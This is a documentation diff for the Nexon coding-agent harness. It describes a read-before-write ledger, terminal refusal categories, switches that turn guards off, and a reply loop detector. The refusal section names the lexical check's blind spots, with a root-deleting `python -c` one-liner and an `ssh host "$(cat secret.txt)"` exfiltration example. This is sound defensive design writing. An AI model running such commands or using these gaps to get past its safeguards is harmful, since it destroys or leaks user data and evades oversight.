@@ -178,6 +178,24 @@ in every mode, and `grep` and `find` skip such files and say how many they skipp
 `edit` may still name a credential file directly, but a path that reaches one through a link is
 refused.
 
+The read-before-write ledger is kept in memory only (never on disk, where full access could forge
+it): `write`/`edit` refuse a file this session has not read or whose size, mtime, inode or ctime
+changed, and the check runs again after an approval card resolves. The small window between that
+recheck and the locked write is a known TOCTOU limitation. Terminal refusal categories (disk wipe,
+unrecoverable deletion, ransomware traits, data exfiltration) are refused in every mode and are a
+lexical approximation, defined and tested by `tests/terminal-refusal.test.ts` along six ways a
+command can be written: a direct verb, a wrapper, a delegated delete (`find -exec`, `xargs`), a
+substitution or subshell, a variable or the home shortcut, and a path spelling. Four things no
+lexical reading of a command can see are deliberately outside it: code an interpreter runs
+(`python -c "import os; os.remove('/')"`, a package script, a build tool), a target only a
+run-time variable names, text a substitution feeds to a remote command
+(`ssh host "$(cat secret.txt)"`), and a command the model builds at run time.
+
+Two settings turn these guards off for troubleshooting, both on by default: `read_before_write`
+(off: `write` and `edit` stop consulting the ledger; the symbolic-link recheck stays) and
+`loop_guard` (off: no reply stream is watched and none is cut). They are global, so turning one
+off affects every conversation.
+
 Every program Nexon runs for a tool (`git`, `bash`, `gh`) is resolved to an absolute path outside
 the working directory first: on Windows a bare name is looked up in the current directory, so a
 repository's own `git.exe` would otherwise run with your rights. A working directory that contains
@@ -261,6 +279,17 @@ the tool calls the model had already asked for: each one is recorded as not run,
 request is still a well-formed conversation. When the provider refuses the conversation because
 the model's own edit of its context was malformed, the harness returns to the last state the
 provider accepted — once per message — and the reply that follows says what went wrong.
+
+A reply that goes round in circles is cut rather than streamed to the end. Reply text, reasoning
+text and tool-call arguments each have their own guard, fed the same way: text is cut into line
+and sentence units, and a window of the last 256 units holding at most 16 distinct ones is a
+loop, as are three long unbroken runs with few distinct words, and the last units repeating one
+period three times in a row — however many distinct units that cycle holds. Output that never
+repeats at all (a counter that keeps counting) is bounded by a ceiling far above any real reply:
+1 MB and ten minutes for text, 16 MB for a tool argument, so writing a large file is never
+mistaken for a loop. The cut emits one `loop_detected` event carrying the repeated units, which
+the page draws as a note; a loop before anything was shown is retried once, a loop after output
+ends the turn with a readable error.
 
 ### Sub-agents
 
